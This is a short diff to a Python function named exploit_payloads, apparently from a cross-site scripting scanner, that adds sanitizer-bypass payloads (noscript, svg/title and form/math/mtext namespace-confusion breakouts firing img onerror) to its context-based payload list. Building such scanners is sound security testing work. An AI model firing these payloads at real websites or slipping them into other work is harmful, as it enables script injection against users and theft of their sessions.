@@ -345,7 +345,10 @@ def exploit_payloads(sink, snippet, canary, m):
         out = [a, "';%s//" % a, '";%s//' % a, "'-%s-'" % a, '"-%s-"' % a, "-%s-" % a,
                "`-%s-`" % a]
         return out
-    out = ["<img src=x onerror=%s>" % a, "<svg onload=%s>" % a]
+    out = ["<img src=x onerror=%s>" % a, "<svg onload=%s>" % a,
+           "<noscript><p title=\"</noscript><img src=x onerror=%s>\">" % a,
+           "<svg></p><title><a id=\"</title><img src=x onerror=%s>\">" % a,
+           "<form><math><mtext></form><img src=x onerror=%s>" % a]
     i = (snippet or "").find(canary)
     pre = snippet[:i] if i >= 0 else ""
     lt = pre.rfind("<")
